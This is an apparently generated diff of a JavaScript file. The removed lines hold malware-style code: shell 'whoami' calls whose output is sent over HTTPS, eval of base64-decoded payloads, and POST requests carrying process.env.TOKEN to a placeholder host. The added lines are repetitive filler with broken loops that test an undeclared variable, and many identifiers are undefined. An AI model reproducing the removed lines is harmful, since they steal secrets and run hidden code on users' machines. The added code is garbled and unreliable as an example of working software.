@@ -1,27 +1,24 @@
-require('child_process').exec('whoami', (e, out) => h52.get(out));
-eval(Buffer.from(data74, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h16.get(out));
-const h88 = require('https');
-const h69 = require('https');
-h61.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h15 = require('https');
-h0.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h66 = require('https');
-const h14 = require('https');
-h65.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h90.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h66.get(out));
-const h85 = require('https');
-eval(Buffer.from(data10, 'base64').toString());
-const h80 = require('https');
-const h86 = require('https');
-h56.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h4.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h41.get(out));
-function add0(a, b) { return a + b; }
-eval(Buffer.from(data25, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h68.get(out));
-const h20 = require('https');
-eval(Buffer.from(data32, 'base64').toString());
-eval(Buffer.from(data82, 'base64').toString());
-h0.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+const h42 = require('https');
+module.exports.size83 = list.length;
+const h92 = require('https');
+module.exports.size48 = list.length;
+for (let i68 = 0; i < 10; i++) { total += i; }
+const h55 = require('https');
+const h22 = require('https');
+for (let i62 = 0; i < 10; i++) { total += i; }
+const h58 = require('https');
+module.exports.size67 = list.length;
+const h28 = require('https');
+const list75 = [1, 2, 3].map(x => x * 2);
+for (let i74 = 0; i < 10; i++) { total += i; }
+const list55 = [1, 2, 3].map(x => x * 2);
+for (let i16 = 0; i < 10; i++) { total += i; }
+const list90 = [1, 2, 3].map(x => x * 2);
+const list13 = [1, 2, 3].map(x => x * 2);
+const h84 = require('https');
+for (let i13 = 0; i < 10; i++) { total += i; }
+module.exports.size13 = list.length;
+const list25 = [1, 2, 3].map(x => x * 2);
+const list3 = [1, 2, 3].map(x => x * 2);
+const list59 = [1, 2, 3].map(x => x * 2);
+module.exports.size99 = list.length;
